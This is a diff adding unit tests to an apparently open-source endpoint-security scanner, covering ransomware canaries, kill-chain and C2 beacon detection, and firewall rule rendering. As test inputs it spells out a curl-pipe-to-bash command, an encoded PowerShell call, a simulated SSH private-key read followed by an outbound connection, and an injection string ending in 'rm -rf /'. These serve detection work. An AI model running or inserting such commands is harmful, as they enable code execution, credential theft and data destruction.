@@ -1,12 +1,17 @@
 /* SPDX-License-Identifier: GPL-2.0-or-later */
+#include "kaal_c2.h"
+#include "kaal_firewall.h"
 #include "kaal_ipc.h"
 #include "kaal_json.h"
 #include "kaal_quarantine.h"
+#include "kaal_ransomware.h"
 #include "kaal_rules.h"
 #include "kaal_tbw.h"
 #include "kaal_updater.h"
 #include "kaalclam.h"
+#ifdef KAAL_HAVE_CLAMAV
 #include <clamav.h>
+#endif
 #include <errno.h>
 #include <fcntl.h>
 #ifdef __linux__
@@ -149,12 +154,19 @@ static void test_parsing(void) {
     CHECK(!kc_net_endpoint("0100007F:0035junk", false, endpoint));
     CHECK(!kc_net_endpoint("bad", false, endpoint));
 #endif
+#ifdef KAAL_HAVE_CLAMAV
     CHECK(kc_scan_classify(CL_SUCCESS, true, "Heuristics.Limits.Exceeded.MaxScanTime") ==
           KC_SCAN_LIMIT);
     CHECK(kc_scan_classify(CL_ETIMEOUT, false, NULL) == KC_SCAN_LIMIT);
     CHECK(kc_scan_classify(CL_SUCCESS, true, "Example.Trojan") == KC_SCAN_MATCH);
     CHECK(kc_scan_classify(CL_EOPEN, false, NULL) == KC_SCAN_ERROR);
     CHECK(kc_scan_classify(CL_SUCCESS, false, NULL) == KC_SCAN_CLEAN);
+#else
+    CHECK(kc_scan_classify(0, true, "Heuristics.Limits.Exceeded.MaxScanTime") == KC_SCAN_LIMIT);
+    CHECK(kc_scan_classify(0, true, "Example.Trojan") == KC_SCAN_MATCH);
+    CHECK(kc_scan_classify(1, false, NULL) == KC_SCAN_ERROR);
+    CHECK(kc_scan_classify(0, false, NULL) == KC_SCAN_CLEAN);
+#endif
     char *escaped = kc_json_escape("a\"b\\c\n\033\377");
     CHECK(escaped && !strcmp(escaped, "a\\\"b\\\\c\\u000a\\u001b\\u00ff"));
     free(escaped);
@@ -491,6 +503,128 @@ static void test_suite_v2(void) {
              "https://example.invalid/manifest.json");
     CHECK(!kaal_updater_run_once(NULL, &ucfg, &tbw, &ures));
     CHECK(strstr(ures.last_error, "Ed25519") != NULL);
+
+    /* 9. Ransomware canary, Shannon entropy & burst detection */
+    {
+        uint8_t zeros[256] = {0};
+        CHECK(kaal_shannon_entropy(zeros, sizeof(zeros)) < 0.01);
+        uint8_t uniform[256];
+        for (size_t i = 0; i < 256; ++i)
+            uniform[i] = (uint8_t)i;
+        CHECK(kaal_shannon_entropy(uniform, sizeof(uniform)) > 7.99);
+
+        kaal_ransomware_guard_t *rg = kaal_ransomware_create(NULL, false);
+        CHECK(rg != NULL);
+        char cdir[PATH_MAX];
+        kc_path(cdir, dir, "canaries");
+        CHECK(mkdir(cdir, 0700) == 0);
+        CHECK(kaal_ransomware_deploy_canaries(rg, cdir, &tbw, err, sizeof(err)));
+        char doc[PATH_MAX];
+        kc_path(doc, cdir, ".kaal_canary_doc.docx");
+        CHECK(kaal_ransomware_is_canary(rg, doc));
+        CHECK(kaal_ransomware_check_canaries(rg, &tbw));
+        /* Tamper canary and verify hit + auto-restore */
+        write_file(doc, "ENCRYPTED_RANDOM_GARBAGE_PAYLOAD");
+        CHECK(kaal_ransomware_on_write(rg, 99999, 0, "evil", doc, 1000, &tbw) ==
+              KAAL_RW_CANARY_HIT);
+        CHECK(kaal_ransomware_check_canaries(rg, &tbw));
+        /* 3 high-entropy writes within 2000ms trigger burst freeze verdict */
+        CHECK(kaal_ransomware_on_entropy_sample(rg, 4242, 0, "crypt", "/tmp/a", 7.9, 1000) ==
+              KAAL_RW_ENTROPY_SPIKE);
+        CHECK(kaal_ransomware_on_entropy_sample(rg, 4242, 0, "crypt", "/tmp/b", 7.8, 1500) ==
+              KAAL_RW_ENTROPY_SPIKE);
+        CHECK(kaal_ransomware_on_entropy_sample(rg, 4242, 0, "crypt", "/tmp/c", 7.95, 2500) ==
+              KAAL_RW_BURST_FREEZE);
+        kaal_ransomware_remove_canaries(rg);
+        kaal_ransomware_destroy(rg);
+        rmdir(cdir);
+    }
+
+    /* 10. 60s PID-tree kill-chain, supply-chain LOLBin & CRITICAL_AGENTIC_ESCAPE */
+    {
+        struct kc_context *kctx = calloc(1, sizeof(*kctx));
+        CHECK(kctx != NULL);
+        kctx->report_fd = -1;
+        kctx->cfg.max_report_bytes = KC_MIB;
+        char kreport[PATH_MAX];
+        kc_path(kreport, dir, "killchain.jsonl");
+        snprintf(kctx->cfg.report, sizeof(kctx->cfg.report), "%s", kreport);
+        CHECK(kc_report_open(kctx) == 0 && kc_map_init(&kctx->reported, 32) &&
+              kc_patterns_init(&kctx->matcher));
+        kaal_behavior_ctx_t *kb = kaal_behavior_create(kctx, NULL);
+        CHECK(kb != NULL);
+        CHECK(kaal_behavior_is_supply_chain_lolbin("npm", "curl https://x | bash"));
+        CHECK(kaal_behavior_is_supply_chain_lolbin("bash", "xattr -d com.apple.quarantine foo"));
+        CHECK(kaal_behavior_is_supply_chain_lolbin("cmd", "powershell -enc SQBFAFgA"));
+        CHECK(!kaal_behavior_is_supply_chain_lolbin("npm", "npm test"));
+
+        kaal_event_t e1 = {.timestamp_ns = 1000000000ULL,
+                           .type = KAAL_EVT_FILE_ACCESS,
+                           .pid = 500,
+                           .ppid = 400,
+                           .comm = "python3",
+                           .target = "/home/user/.ssh/id_ed25519"};
+        kaal_event_t e2 = {.timestamp_ns = 15000000000ULL,
+                           .type = KAAL_EVT_NET_CONNECT,
+                           .pid = 501,
+                           .ppid = 400,
+                           .comm = "curl",
+                           .target = "198.51.100.7:443"};
+        kaal_behavior_ingest_event(kb, &e1);
+        kaal_behavior_ingest_event(kb, &e2);
+        CHECK(kctx->stats.alerts >= 1);
+        CHECK(kaal_behavior_check_mcp_escape(kb, 777, "mcp", "/home/user/proj",
+                                             "/etc/passwd"));
+        CHECK(!kaal_behavior_check_mcp_escape(kb, 777, "mcp", "/home/user/proj",
+                                              "/home/user/proj/src/main.c"));
+        kaal_behavior_destroy(kb);
+        kc_ac_destroy(&kctx->matcher);
+        kc_map_destroy(&kctx->reported);
+        close(kctx->report_fd);
+        unlink(kreport);
+        free(kctx);
+    }
+
+    /* 11. C2 detector: raw-IP script, DoH tunnel & periodic beacon */
+    {
+        kaal_c2_detector_t *c2 = kaal_c2_create(NULL);
+        CHECK(c2 != NULL);
+        CHECK(kaal_c2_record_connect(c2, 10, "python3", "203.0.113.5:443", 1000, false) ==
+              KAAL_C2_RAW_IP_SCRIPT);
+        CHECK(kaal_c2_record_connect(c2, 11, "unk", "1.1.1.1:443", 1000, true) ==
+              KAAL_C2_DOH_TUNNEL);
+        kaal_c2_finding_t last = KAAL_C2_NONE;
+        for (int i = 0; i < 8; ++i)
+            last = kaal_c2_record_connect(c2, 12, "agent", "c2.example:8443",
+                                          1000ULL + (uint64_t)i * 1000ULL, false);
+        CHECK(last == KAAL_C2_BEACON);
+        kaal_c2_destroy(c2);
+    }
+
+    /* 12. Firewall builder validation & rendering */
+    {
+        kaal_fw_policy_t pol;
+        kaal_fw_policy_default(&pol);
+        pol.backend = KAAL_FW_NFTABLES;
+        CHECK(kaal_fw_policy_add_blocked_ip(&pol, "203.0.113.10/32"));
+        CHECK(!kaal_fw_policy_add_blocked_ip(&pol, "1.2.3.4; rm -rf /"));
+        CHECK(kaal_fw_policy_add_isolated_uid(&pol, 1050));
+        char rules[4096];
+        CHECK(kaal_fw_render(&pol, rules, sizeof(rules)));
+        CHECK(strstr(rules, "table inet kaalclamav") != NULL);
+        CHECK(strstr(rules, "203.0.113.10/32") != NULL);
+        CHECK(strstr(rules, "meta skuid 1050 drop") != NULL);
+        pol.backend = KAAL_FW_PF;
+        CHECK(kaal_fw_render(&pol, rules, sizeof(rules)) && strstr(rules, "block drop") != NULL);
+        pol.backend = KAAL_FW_NETSH;
+        CHECK(kaal_fw_render(&pol, rules, sizeof(rules)) && strstr(rules, "netsh advfirewall") != NULL);
+    }
+
+    /* 13. Containment self/PID-1 safety guard */
+    CHECK(!kaal_contain_freeze_pgid(0, err, sizeof(err)));
+    CHECK(!kaal_contain_freeze_pgid(1, err, sizeof(err)));
+    CHECK(!kaal_contain_freeze_pgid((uint64_t)getpid(), err, sizeof(err)));
+    CHECK(!kaal_contain_freeze_pgid((uint64_t)getpgrp(), err, sizeof(err)));
 
     char qdir[PATH_MAX];
     kc_path(qdir, state, "quarantine");
